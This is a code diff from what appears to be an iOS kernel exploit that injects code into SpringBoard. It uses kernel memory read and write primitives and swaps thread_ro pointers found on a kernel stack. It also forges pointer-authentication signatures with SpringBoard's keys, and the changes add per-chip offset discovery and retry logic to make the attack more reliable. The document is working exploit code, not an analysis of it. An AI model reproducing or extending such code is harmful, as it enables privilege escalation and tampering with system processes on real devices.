@@ -74,7 +74,13 @@ static int kw(const char *what, uint64_t a, uint64_t v) { g_writes++; int e = fc
 // a message instead of a read of a wild address, which would panic.
 static uint64_t g_task;
 static int kp_ok(uint64_t p) { return p && !(p & 7) && ((p >> 40) & 0xffff) == ((g_task >> 40) & 0xffff); }
-static uint64_t tbl_decode(uint64_t v) { v = fc_strip(v); return (v & 0x400000000000ull) ? (v & ~0x1full) : ((v & 0xFFFFBFFFFFFFC000ull) | 0x400000000000ull); }
+// A kalloc array pointer (is_table) keeps its size in its low bits and its kind in one address bit, the one below
+// the sign bits: bit 46 on kernels with 47-bit addresses, bit 38 with 39-bit ones. Bit set: an element of a zone,
+// size class in the low 5 bits. Bit clear: whole pages, page count in the low 14 bits, and the bit belongs back in.
+static uint64_t tbl_decode(uint64_t v) {
+    uint64_t kind = fc_kernel_39bit() ? 0x4000000000ull : 0x400000000000ull; v = fc_strip(v);
+    return (v & kind) ? (v & ~0x1full) : ((v & ~(kind | 0x3fffull)) | kind);
+}
 // Kernel address of the port behind a name of this app. The entry table is reallocated whenever it grows, and reading
 // freed memory panics (MTE): the table pointer is read again after the entry and must not have moved. Used once.
 static uint64_t port_of(mach_port_name_t name) {
@@ -96,7 +102,8 @@ static uint64_t thread_of_port(mach_port_name_t name) {
 static uint64_t own_thread(pthread_t t, uint32_t *ctid) {
     uint64_t tid = 0, v[2] = {0}, th = thread_of_port(pthread_mach_thread_np(t)); pthread_threadid_np(t, &tid);
     // only an address in the neighbourhood of a known thread is read at all
-    if (!th || (th & 0xf) || !g_first || ((th ^ g_first) & 0x00fffff000000000ull)) { L(@"[INJ] thread port 0x%x leads to 0x%llx - not a thread", pthread_mach_thread_np(t), th); return 0; }
+    // (threads are 8-byte aligned: on the iPad Air 5 one sits at ...0b48)
+    if (!th || (th & 0x7) || !g_first || ((th ^ g_first) & 0x00fffff000000000ull)) { L(@"[INJ] thread port 0x%x leads to 0x%llx - not a thread (this task's first thread is 0x%llx)", pthread_mach_thread_np(t), th, g_first); return 0; }
     if (kr(th + O->i_th_ctid - 8, v, 16)) return 0;
     if (v[0] != tid) { L(@"[INJ] thread 0x%llx has id 0x%llx, expected 0x%llx", th, v[0], tid); return 0; }
     if (ctid) *ctid = (uint32_t)v[1]; return th;
@@ -260,10 +267,16 @@ static int swap_ports(uint64_t tro, uint32_t mask, mach_port_t port, uint32_t be
     if (!kp_ok(ks)) { L(@"[INJ] helper kernel stack not found (0x%llx 0x%llx)", H, ks); e = -1; }
     // The frame of the sleeping call lies near the top of the 16 KB stack: read downwards from there, 0x200 bytes at a
     // time, and look after every step (the fake lock is held meanwhile - every read saved shortens that).
+    // The frame: the dummy's thread_ro, the mask two words on, the dummy thread and the helper thread at +7 and +8.
+    // On most kernels the helper thread also stands three words before it; 27.0.1 on A16 keeps something else there,
+    // so that word decides only when the four others match in more than one place.
     int lowest = 0x4000;
     for (int at = 0x4000 - 0x200; !e && at >= 0 && !slot; at -= 0x200) { if (kr(ks + at, pg + at, 0x200)) break; lowest = at;
         for (int o = lowest + 0x18; o + 0x48 <= 0x4000; o += 8) { uint64_t *q = (uint64_t *)(pg + o);
             if (q[0] == D_tro && q[2] == mask && q[7] == g_D && q[8] == H && q[-3] == H) slot = ks + o; } }
+    if (!e && !slot && lowest == 0) { int n = 0; uint64_t only = 0;
+        for (int o = 0x18; o + 0x48 <= 0x4000; o += 8) { uint64_t *q = (uint64_t *)(pg + o); if (q[0] == D_tro && q[2] == mask && q[7] == g_D && q[8] == H) { n++; only = ks + o; } }
+        if (n == 1) { slot = only; L(@"[INJ] saved thread_ro found by four of its five neighbours (stack +0x%llx)", only - ks); } }
     if (!e && !slot) {      // diagnostic: every place on the stack that holds the dummy's thread_ro, with its neighbours
         for (int o = lowest + 0x50; o + 0x68 <= 0x4000; o += 8) { uint64_t *q = (uint64_t *)(pg + o); if (q[0] != D_tro) continue;
             NSMutableString *m2 = [NSMutableString string]; for (int k = -10; k <= 12; k++) [m2 appendFormat:@" %d:%@", k, q[k] == D_tro ? @"TRO" : q[k] == g_D ? @"D" : q[k] == H ? @"H" : q[k] == mask ? @"MASK" : q[k] == g_O ? @"O" : [NSString stringWithFormat:@"%llx", q[k]]];
@@ -353,8 +366,8 @@ int inject_bootstrap(void) { int r = -1; pthread_t t; if (pthread_create(&t, NUL
 // ---------------- injection offsets, found on the device ----------------
 // Nine fields have had the same value on every 27.0 kernel looked at (7 kernels, A13 ... M5) and are checked by the
 // reads of the bootstrap before anything is written (see INJECT_OFFSETS.md): they are defaults here. The fields of
-// struct thread behind machine.jop_pid move from chip to chip (0x408 ... 0x428 for t_tro), always together:
-//     ctid = t_tro + 0xd8 (thread_id is the word before it), mutex = t_tro + 0x20, mach_exc_info = t_tro - 0x60.
+// struct thread behind machine.jop_pid move from chip to chip (0x408 ... 0x428 for t_tro), together:
+//     mutex = t_tro + 0x20, mach_exc_info = t_tro - 0x60, ctid = t_tro + 0xd8 (0xd0 on A13; thread_id is the word before it).
 // So: read this app's newest kernel thread (0x600 bytes; the thread zone element is >= 0x780 everywhere), find one of
 // this app's own thread ids in it, and check the four neighbours that can be checked:
 //     list link before t_tro ends at the task's queue head, *t_tro points back to the thread, the state byte before
@@ -380,7 +393,19 @@ static int inj_discover(void) {
         L(@"[INJ] offsets: %d own thread ids (first 0x%llx); small words in the thread:%@", ntid, ntid ? tids[0] : 0, m); }
     CHECK(nx == 1, "offsets: thread id found %d times in the first thread", nx);
     if (kr(g_task, kb, KW)) return -1;
-    uint32_t ctid = X + 8, tro = ctid - 0xd8, mtx = tro + 0x20, exc = tro - 0x60; uint64_t lk[2], trop, e3[3]; memcpy(lk, tb + tro - 0x10, 16); memcpy(&trop, tb + tro, 8); memcpy(e3, tb + exc, 24);
+    // t_tro is looked for, not computed from ctid: the distance between the two is 0xd8 on most kernels and 0xd0 on
+    // A13 (t_tro 0x408 there). It is the one word that follows a list link ending at the task's queue head and
+    // points to a thread_ro whose first word points back to this thread.
+    uint32_t ctid = X + 8, tro = 0; int ntro = 0;
+    for (uint32_t o = 0x380; o + 8 <= ctid && o + 8 <= TW; o += 8) {
+        uint64_t prev, cand; memcpy(&prev, tb + o - 8, 8); memcpy(&cand, tb + o, 8);
+        if (((prev ^ head) << 8) != 0 || !kp_ok(cand)) continue;
+        uint64_t back[3]; if (kr(cand, back, 0x18) || ((back[0] ^ th) & 0xffffffffffull)) continue;
+        if (!ntro++) tro = o;
+    }
+    CHECK(ntro == 1, "offsets: t_tro found %d times below ctid (0x%x)", ntro, ctid);
+    CHECK(ctid - tro == 0xd8 || ctid - tro == 0xd0, "offsets: ctid (0x%x) and t_tro (0x%x) are 0x%x apart, a distance not seen before", ctid, tro, ctid - tro);
+    uint32_t mtx = tro + 0x20, exc = tro - 0x60; uint64_t lk[2], trop, e3[3]; memcpy(lk, tb + tro - 0x10, 16); memcpy(&trop, tb + tro, 8); memcpy(e3, tb + exc, 24);
     CHECK(((lk[1] ^ head) << 8) == 0, "offsets: list link before t_tro (0x%x) is 0x%llx / 0x%llx, queue head 0x%llx", tro, lk[0], lk[1], head);
     CHECK((*(uint32_t *)(tb + mtx - 8) >> 24) == 0x07, "offsets: state word before the mutex (0x%x) is 0x%08x", mtx, *(uint32_t *)(tb + mtx - 8));
     CHECK(!e3[0] && !e3[1] && !e3[2], "offsets: mach_exc_info (0x%x) is not zero", exc);
@@ -505,8 +530,8 @@ static int bootstrap_main(void) {
     uint64_t ths[8], tros[8]; static uint8_t tw[8][WIN]; int nth = 0; uint64_t th = k64(SBT + O->i_task_threads); const uint32_t LO = O->i_th_excinfo - 0x20;
     // Soon after boot a workqueue thread can stand among the first threads for a while (2026-11-20 21:11 and 21:13:
     // "1 regular threads", "2 regular threads", 55 s and 75 s after SpringBoard came up). It goes away by itself:
-    // the walk is repeated for up to half a minute before the bootstrap gives up.
-    for (int attempt = 0; attempt < (g_target ? 3 : 16); attempt++) {
+    // the walk is repeated for up to a minute before the bootstrap gives up.
+    for (int attempt = 0; attempt < (g_target ? 3 : 31); attempt++) {
         uint32_t stop = 0; int hops = 0; nth = 0; th = k64(SBT + O->i_task_threads);
         while (th && th != SBT + O->i_task_threads && nth < 8) {
             CHECK(kp_ok(th), "thread list link 0x%llx", th);
@@ -515,7 +540,11 @@ static int bootstrap_main(void) {
             if (g_target && ++hops > 64) break;
             // active bits: 0x07 = active, ipc_active, started. A thread of an ordinary app may also carry 0x08 (fixed
             // scheduling parameters: its main thread) and 0x40 (parked while the app is suspended).
-            if (((*(uint32_t *)(m - 8) >> 24) & (g_target ? 0xB7 : 0xFF)) != 0x07) { stop = *(uint32_t *)(m - 8); if (!g_target) break;
+            // SpringBoard: right after a respring such a thread goes away by itself within seconds, so the walk first
+            // waits, 8 s. On A15 - A17 phones one stays for good as SpringBoard's second thread (flags 0x0f; seen on
+            // iPhone14,7, a 13 Pro Max and, after an earlier injection of the same boot, on a 15 Pro Max): after
+            // the 8 s it is stepped over like in an app, at most four of them.
+            if (((*(uint32_t *)(m - 8) >> 24) & (g_target ? 0xB7 : 0xFF)) != 0x07) { stop = *(uint32_t *)(m - 8); if (!g_target && (attempt < 4 || ++hops > 4)) break;
                 th = *(uint64_t *)(tw[nth] + (O->i_th_tro - 0x10 - LO)); continue; }        // an app: workqueue threads are skipped
             if (g_target) { uint64_t tr[8] = {0}, trp = *(uint64_t *)(tw[nth] + (O->i_th_tro - LO)); int mine = 0;      // the thread must belong to the target
                 if (!kp_ok(trp) || kr(trp, tr, 0x40)) return -1; for (int j = 1; j < 8; j++) if (((tr[j] ^ SBT) & 0xffffffffffull) == 0) mine = 1;
@@ -523,20 +552,26 @@ static int bootstrap_main(void) {
             ths[nth] = th; tros[nth] = *(uint64_t *)(tw[nth] + (O->i_th_tro - LO)); th = *(uint64_t *)(tw[nth] + (O->i_th_tro - 0x10 - LO)); nth++;
         }
         if (nth >= (g_target ? 2 : 3)) break;
-        L(@"[INJ] SpringBoard thread list: %d regular thread(s), then one with flags word 0x%08x - waiting (%d)", nth, stop, attempt + 1);
-        if (attempt < (g_target ? 2 : 15)) sleep(2);
+        if (!g_target && attempt == 0) L(@"[INJ] a thread of another kind stands among SpringBoard's first ones: waiting a few seconds for it to go, please keep the app open");
+        if (g_target || attempt % 5 == 4) L(@"[INJ] SpringBoard thread list: %d regular thread(s), then one with flags word 0x%08x - waiting (%d)", nth, stop, attempt + 1);
+        if (attempt < (g_target ? 2 : 30)) sleep(2);
     }
     CHECK(nth >= (g_target ? 2 : 3), "SpringBoard thread list (%d regular threads)", nth);
     if (kr(ths[0] + O->i_th_jop - 8, q, 0x18)) return -1; uint64_t jop = q[1];
     STEP("own task 0x%llx; SpringBoard task 0x%llx, %d regular threads, key selector 0x%llx", g_task, SBT, nth, jop);
 
     // signer
-    if (!g_nopac) {
+    // An earlier attempt of this run that got past this point left a signer with SpringBoard's keys: it is used again
+    // (a second one would sign the same as the first, which the check below takes for a switch that did not happen).
+    static uint64_t signer_for;
+    if (!g_nopac && signer_for == jop) STEP("signer of the earlier attempt is used again");
+    else if (!g_nopac) {
     pthread_t st; pthread_create(&st, NULL, (void *(*)(void *))rc_signer_entry, (void *)g_sg); usleep(100000);
     uint64_t SG = own_thread(st, NULL), J = SG + O->i_th_jop; CHECK(SG, "signer kernel thread");
     uint64_t own = inj_sign(1, 0x180001000ull, 0x1234);
+    CHECK(own != 0x180001000ull, "this app runs without pointer signing (it was re-signed as plain arm64, or its arm64e CPU subtype was changed): sign the IPA with a tool that keeps both slices of the binary as they are");
     if (kw("signer key selector", J, jop)) return -1;
-    usleep(20000); uint64_t theirs = inj_sign(1, 0x180001000ull, 0x1234); CHECK(theirs && theirs != own, "signer key switch (%llx / %llx)", own, theirs);
+    usleep(20000); uint64_t theirs = inj_sign(1, 0x180001000ull, 0x1234); CHECK(theirs && theirs != own, "signer key switch (%llx / %llx)", own, theirs); signer_for = jop;
     }
     g_pump_sign = sign_fn;
 
